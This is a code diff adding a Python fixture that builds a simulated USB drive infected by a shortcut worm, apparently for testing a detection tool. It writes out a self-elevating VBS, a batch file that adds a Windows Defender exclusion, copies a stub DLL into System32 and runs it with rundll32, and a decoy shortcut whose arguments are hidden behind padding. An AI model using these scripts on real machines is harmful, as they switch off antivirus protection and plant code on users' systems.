@@ -204,6 +204,57 @@ def make_sample_drive(dest) -> "pathlib.Path":
     return root
 
 
+
+def make_shortcut_worm_drive(dest, label: str = "MYDRIVE") -> "pathlib.Path":
+    """A drive after a USB shortcut worm has run on it.
+
+    Modelled on a real infection: the user's files moved into a folder, a
+    look-alike shortcut beside it that runs a VBS from a stash of generated
+    names, a batch file that adds Defender exclusions and installs a DLL
+    kept as `.dat`, and opens the real folder as a decoy. Nothing here can
+    run on Linux, and the "DLL" is a bare MZ header.
+    """
+    import pathlib as _pl
+    from .shortcuts import SW_SHOWMINNOACTIVE, build_lnk
+
+    root = _pl.Path(dest)
+    root.mkdir(parents=True, exist_ok=True)
+    files = root / label
+    files.mkdir(exist_ok=True)
+    (files / "thesis-final.docx").write_bytes(b"PK\x03\x04" + b"\x00" * 64)
+    (files / "photos").mkdir(exist_ok=True)
+    (files / "photos" / "trip.jpg").write_bytes(b"\xff\xd8\xff" + b"\x00" * 64)
+
+    stash = root / "sysvolume"
+    stash.mkdir(exist_ok=True)
+    (stash / "u104729.vbs").write_text(
+        'If Not WScript.Arguments.Named.Exists("u55821") Then\r\n'
+        '\tSet sh = CreateObject("Shell.Application")\r\n'
+        '\tsh.ShellExecute "wscript.exe", """" & WScript.ScriptFullName & '
+        '""" /u55821", "", "runas", 1\r\n\tWScript.Quit\r\nEnd If\r\n'
+        'Set fs = CreateObject("Scripting.FileSystemObject")\r\n'
+        'pp = fs.GetParentFolderName(WScript.ScriptFullName)\r\n'
+        'CreateObject("WScript.Shell").Run "cmd.exe /c " & Chr(34) & pp & '
+        '"\\u738201.bat" & Chr(34), 0\r\n')
+    (stash / "u738201.bat").write_text(
+        "@echo off\n"
+        f'explorer "%~dp0..\\{label}"\n'
+        'if not exist "C:\\Windows\\System32\\u902113.dll" (\n'
+        "  powershell -Command \"Add-MpPreference -ExclusionPath '%~dp0';\"\n"
+        '  copy /Y "%~dp0u902113.dat" "C:\\Windows\\System32\\u902113.dll"\n'
+        "  C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\u902113.dll,Entry 1\n"
+        ")\n")
+    (stash / "u902113.dat").write_bytes(b"MZ\x90\x00" + b"\x00" * 60)
+
+    # The launcher: named like the folder, folder icon, padded arguments.
+    args = " " * 120 + r'/e:VBScript "sysvolume\u104729.vbs"'
+    (root / f"{label}.lnk").write_bytes(build_lnk(
+        r"C:\Windows\System32\wscript.exe", args,
+        icon=r"%SystemRoot%\System32\shell32.dll", icon_index=4,
+        show_command=SW_SHOWMINNOACTIVE))
+    return root
+
+
 PAYLOADS: dict[str, tuple] = {
     "windows-ducky": (windows_ducky, _device("1b4f", "9205", "SparkFun", "Pro Micro"),
                       "Rubber Ducky: Run dialog -> encoded PowerShell"),
